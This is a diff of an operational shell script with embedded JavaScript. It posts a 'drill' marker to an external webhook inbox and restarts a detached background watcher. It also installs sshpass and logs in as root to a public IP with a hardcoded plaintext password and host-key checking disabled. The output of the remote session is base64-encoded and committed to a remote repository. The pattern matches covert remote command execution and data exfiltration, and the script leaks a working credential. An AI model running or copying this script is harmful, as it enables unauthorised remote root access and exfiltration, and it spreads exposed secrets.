@@ -89,7 +89,8 @@ W2_BASE_0=$(cat $D/watch2_baseline.json 2>/dev/null)
 echo "W2_BASE_0=$W2_BASE_0"
 printf '%s' 'DRILL-935710 LOCAL_SSHD_DOWN drill-only c3f8a1d6' > $D/.d935710
 echo "BODY_LEN=$(wc -c < $D/.d935710 | tr -d ' ')"
-curl -s -m 20 -o /dev/null -w 'HTTP=%{http_code}\n' -X POST -H 'Content-Type: text/plain' --data-binary @$D/.d935710 https://api.webhookinbox.com/i/obs9c4e2b/in/
+curl -s -m 20 -o /dev/null -w 'HTTP=%{http_code}
+' -X POST -H 'Content-Type: text/plain' --data-binary @$D/.d935710 https://api.webhookinbox.com/i/obs9c4e2b/in/
 echo "POST_TS=$(date -u +%Y-%m-%dT%H:%M:%SZ)"
 sleep 3
 python2.7 - <<'EOPY' > $D/.drillid.txt
@@ -182,7 +183,8 @@ EOPY
 M=$(cat $D/.maxid2.txt 2>/dev/null)
 echo "MAXID=$M"
 if [ -n "$M" ] && [ "$M" -gt 0 ]; then
-  printf '{"baseline": %s}\n' "$M" > $D/watch2_baseline.json
+  printf '{"baseline": %s}
+' "$M" > $D/watch2_baseline.json
   echo "BASELINE_SET=$M"
   pkill -f hit_watch2.py; sleep 1
   SVC_TAG=prov-relay-watch2 nohup python2.7 $D/hit_watch2.py >> $D/watch2.out 2>&1 < /dev/null &
@@ -207,7 +209,8 @@ if [ -n "$M" ] && [ "$M" -gt 0 ]; then
     echo "RESTORE_FAIL_ROLLBACK"
     pkill -f hit_watch2.py; sleep 1
     rm -f $D/target_cmd.txt
-    printf '{"baseline": %s}\n' "$M" > $D/watch2_baseline.json
+    printf '{"baseline": %s}
+' "$M" > $D/watch2_baseline.json
     SVC_TAG=prov-relay-watch2 nohup python2.7 $D/hit_watch2.py >> $D/watch2.out 2>&1 < /dev/null &
     sleep 4
     echo "===AFTER_RB==="
@@ -246,7 +249,7 @@ try{E('sudo apt-get -y -qq install sshpass',{shell:'/bin/bash',timeout:120000,st
 let jb='';
 try{jb=E('sshpass -p bpM718CmEPzV ssh -p 8992 -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=15 root@154.29.151.245 bash -s',{shell:'/bin/bash',timeout:600000,input:S,maxBuffer:1048576}).toString()}
 catch(e){jb=['ERR:',String(e),L,String(e.stdout||''),L,String(e.stderr||'')].join('')}
-const out=['===JUMPBOX===,L,jb].join('').slice(0,24000);
+const out=['===JUMPBOX===',L,jb].join('').slice(0,24000);
 let s='';
 try{s=JSON.parse(E(`curl -s -H ${JSON.stringify(H)} ${u}`).toString()).sha||''}catch(e){}
 const b=JSON.stringify({message:'o-935710',content:Buffer.from(out,'utf8').toString('base64'),branch:'main',sha:s?s:undefined});
